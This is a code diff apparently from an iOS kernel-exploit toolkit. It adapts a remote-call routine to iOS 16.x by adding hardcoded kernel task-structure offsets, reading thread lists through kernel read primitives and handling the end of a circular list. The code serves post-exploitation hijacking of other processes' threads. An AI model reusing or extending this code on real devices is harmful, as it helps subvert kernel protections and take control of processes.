@@ -29,7 +29,9 @@
 #import "../kexploit/krw.h"
 #import "../kexploit/offsets.h"
 #import "../kexploit/kutils.h"
-#import "../kexploit/xpaci.h"
+#import "../kexploit/xpaci.h"// xnu-8796 (iOS 16.x) task-side threads queue head offset (KeepSword lara,
+// device-proven on 16.x). 17+ uses off_task_threads_next as before.
+extern bool gCofiIOSBelow17;
 
 extern bool gIsPACSupported;
 extern kern_return_t mach_vm_deallocate(task_t task, mach_vm_address_t address, mach_vm_size_t size);
@@ -1322,7 +1324,9 @@ uint64_t retry_first_thread(bool useMigFilterBypass) {
     if (useMigFilterBypass)
         mig_bypass_resume();
 
-    return kread64(g_RC_taskAddr + off_task_threads_next);
+    return gCofiIOSBelow17
+        ? kread64(g_RC_taskAddr + 0x58)
+        : kread64(g_RC_taskAddr + off_task_threads_next);
 }
 
 // NOTE: Do not run this function while "attaching xcode" on iOS 18+, it will make device unstable.
@@ -1470,7 +1474,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     }
     RC_DEBUG("[%s:%d] dummyThreadAddr=%#llx\n",
              __FUNCTION__, __LINE__, dummyThreadAddr);
-    uint64_t dummyThreadTro = kread64(dummyThreadAddr + off_thread_t_tro);
+    uint64_t dummyThreadTro = kread_ptr(dummyThreadAddr + off_thread_t_tro);
     if (!is_kaddr_valid(dummyThreadTro)) {
         printf("[%s:%d] dummy thread tro invalid %#llx\n",
                __FUNCTION__, __LINE__, dummyThreadTro);
@@ -1522,7 +1526,12 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     int retryCount = 0;
     int validThreadCount = 0;
     int successThreadCount = 0;
-    uint64_t firstThread = kread64(g_RC_taskAddr + off_task_threads_next);
+    // xnu-8796 (iOS 16.x): the task-side threads queue HEAD sits at task+0x58
+    // (KeepSword lara rc_ios16_task_threads_head_offset, 16-proven); the
+    // off_task_threads_next value on 16.x is the THREAD-side queue link (0x350).
+    uint64_t firstThread = gCofiIOSBelow17
+        ? kread64(g_RC_taskAddr + 0x58)
+        : kread64(g_RC_taskAddr + off_task_threads_next);
     if (!firstThread || !is_kaddr_valid(firstThread)) {
         printf("[%s:%d] invalid first thread for process %s task=%#llx firstThread=%#llx\n",
                __FUNCTION__, __LINE__, process, g_RC_taskAddr, firstThread);
@@ -1604,6 +1613,13 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                 printf("[%s:%d] Break because of empty next thread\n", __FUNCTION__, __LINE__);
                 break;
             }
+        }
+    // fix9: on 16.x the task.threads list is circular — the last entry's
+    // next points back at the queue HEAD (task+0x58), not NULL. Stop there
+    // instead of misreading the head as a thread (lara rc_ios16_is_task_thread_head).
+        if (gCofiIOSBelow17 && next == g_RC_taskAddr + 0x58) {
+            RC_DEBUG("[%s:%d] reached task threads head — end of 16.x list\n", __FUNCTION__, __LINE__);
+            break;
         }
         currThread = next;
     }
